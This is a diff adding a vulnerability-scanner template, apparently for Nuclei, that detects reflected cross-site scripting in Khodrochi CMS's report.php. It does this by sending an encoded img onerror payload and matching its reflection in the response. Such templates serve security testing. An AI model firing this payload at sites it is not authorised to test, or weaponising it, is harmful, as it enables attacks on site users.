@@ -1,0 +1,21 @@
+id: khodrochi-cms-xss
+info:
+  name: Khodrochi CMS - Cross Site Scripting
+  severity: medium
+  tags:
+  - khodrochi
+  - cms
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/specification/report.php?q=%22%3E%3Cimg%20src=x%20onerror=prompt(document.domain)%3E'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(header, "text/html")
+    - contains(body, "class=\"cons_form") && contains(body, "><img src=x onerror=prompt(document.domain)>")
+    condition: and
